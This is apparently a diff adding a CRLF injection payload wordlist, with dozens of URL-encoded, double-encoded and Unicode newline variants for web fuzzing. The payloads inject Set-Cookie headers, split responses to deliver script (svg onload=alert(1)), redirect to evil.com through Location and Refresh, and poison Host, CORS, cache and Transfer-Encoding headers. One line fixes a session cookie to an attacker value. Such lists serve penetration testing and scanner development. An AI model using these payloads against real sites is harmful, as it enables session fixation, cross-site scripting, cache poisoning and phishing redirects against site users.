@@ -1,0 +1,68 @@
+%0d%0aSet-Cookie:crlf=injection
+%0D%0ASet-Cookie:crlf=injection
+%0d%0a%09Set-Cookie:crlf=injection
+%0d%0a Set-Cookie:crlf=injection
+%0a%0dSet-Cookie:crlf=injection
+%0aSet-Cookie:crlf=injection
+%0dSet-Cookie:crlf=injection
+%23%0d%0aSet-Cookie:crlf=injection
+%23%0aSet-Cookie:crlf=injection
+%23%0dSet-Cookie:crlf=injection
+%3f%0d%0aSet-Cookie:crlf=injection
+%3f%0aSet-Cookie:crlf=injection
+%3f%0dSet-Cookie:crlf=injection
+%25%30%64%25%30%61Set-Cookie:crlf=injection
+%25%30aSet-Cookie:crlf=injection
+%250aSet-Cookie:crlf=injection
+%250d%250aSet-Cookie:crlf=injection
+%2520%250aSet-Cookie:crlf=injection
+%25250aSet-Cookie:crlf=injection
+%2525250aSet-Cookie:crlf=injection
+%2F%2E%2E%0d%0aSet-Cookie:crlf=injection
+%3f%0d%0a%0d%0aSet-Cookie:crlf=injection
+%5cr%5cnSet-Cookie:crlf=injection
+%5Cr%5CnSet-Cookie:crlf=injection
+%u000aSet-Cookie:crlf=injection
+%u000dSet-Cookie:crlf=injection
+%u000d%u000aSet-Cookie:crlf=injection
+%c4%8d%c4%8aSet-Cookie:crlf=injection
+%e5%98%8a%e5%98%8dSet-Cookie:crlf=injection
+%e5%98%8a%e5%98%8d%e5%98%8a%e5%98%8dSet-Cookie:crlf=injection
+%ff%0dSet-Cookie:crlf=injection
+%00%0d%0aSet-Cookie:crlf=injection
+%0d%0aContent-Length:0%0d%0a%0d%0a
+%0d%0aContent-Type:text/html%0d%0a%0d%0a<svg onload=alert(1)>
+%0d%0aContent-Length:35%0d%0aX-XSS-Protection:0%0d%0a%0d%0a<svg onload=alert(1)>
+%0d%0aLocation:https://evil.com
+%0d%0aLocation:%20https://evil.com
+%0d%0aRefresh:0;url=https://evil.com
+%0d%0aLink:<https://evil.com>;rel=dns-prefetch
+%0d%0aX-Forwarded-For:127.0.0.1
+%0d%0aX-Forwarded-Host:evil.com
+%0d%0aHost:evil.com
+%0d%0aAccess-Control-Allow-Origin:*
+%0d%0aAccess-Control-Allow-Origin:https://evil.com%0d%0aAccess-Control-Allow-Credentials:true
+%0d%0aSet-Cookie:session=attacker
+%0d%0aSet-Cookie:crlf=injection;SameSite=None;Secure
+%0d%0aCache-Control:public,max-age=31536000
+%0d%0aX-Cache:HIT
+%0d%0aTransfer-Encoding:chunked
+%0d%0a%0d%0a<svg onload=alert(1)>
+%0d%0a%0d%0a%0d%0a<svg onload=alert(1)>
+%0d%0aSet-Cookie:crlf=injection%0d%0a%0d%0a<svg onload=alert(1)>
+/%0d%0aSet-Cookie:crlf=injection
+/%250aSet-Cookie:crlf=injection
+/%0d%0a/..%2f
+/..%0d%0aSet-Cookie:crlf=injection
+?%0d%0aSet-Cookie:crlf=injection
+&%0d%0aSet-Cookie:crlf=injection
+;%0d%0aSet-Cookie:crlf=injection
+%00Set-Cookie:crlf=injection
+%E5%98%8A%E5%98%8DSet-Cookie:crlf=injection
+%EF%BB%BF%0d%0aSet-Cookie:crlf=injection
+%E2%80%A8Set-Cookie:crlf=injection
+%E2%80%A9Set-Cookie:crlf=injection
+%0d%0a%20Set-Cookie:crlf=injection
+%0d%09Set-Cookie:crlf=injection
+%0a%20Set-Cookie:crlf=injection
+%0a%09Set-Cookie:crlf=injection
